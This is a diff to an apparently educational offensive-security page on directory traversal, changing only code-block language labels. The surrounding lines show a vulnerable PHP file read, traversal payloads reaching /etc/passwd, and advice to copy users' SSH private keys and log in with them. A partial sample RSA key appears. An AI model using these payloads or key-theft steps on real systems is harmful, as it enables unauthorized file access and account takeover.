@@ -21,7 +21,7 @@ file_get_contents("/var/www/html/uploads/" . $_GET['file']);
 
 Because the attacker can directory control the `?file=` URL parameter, they can use **Directory Traversal** sequences to go up into parent directories and read any file. Look at the following example:
 
-<pre class="language-bash"><code class="lang-bash"><strong># ?file=file.txt
+<pre class="language-bash"><code class="lang-shellscript"><strong># ?file=file.txt
 </strong>/var/www/html/uploads/file.txt
 <strong># ?file=../etc/passwd
 </strong>/var/www/html/uploads/../../../../etc/passwd
@@ -97,7 +97,7 @@ If you're lucky, and running as `root`, the read-protected `/var/lib/mlocate/mlo
 
 The `/home` folder often contains an SSH private key file that is only readable by the user but can be used to log into that user remotely. When you are able to read this file, copy it to your attacking machine and use `ssh -i` to authenticate with the private key:
 
-<pre class="language-shell-session" data-title="Attacker"><code class="lang-shell-session"><strong>$ cat id_rsa  # Downloaded private key
+<pre class="language-shellscript" data-title="Attacker"><code class="lang-shellscript"><strong>$ cat id_rsa  # Downloaded private key
 </strong>-----BEGIN RSA PRIVATE KEY-----
 MIIEpAIBAAKCAQEAtc7FngGLGz9oReOq2b7k2grTgvQGtP+Yax3it73ZGuxASVKq
 ...
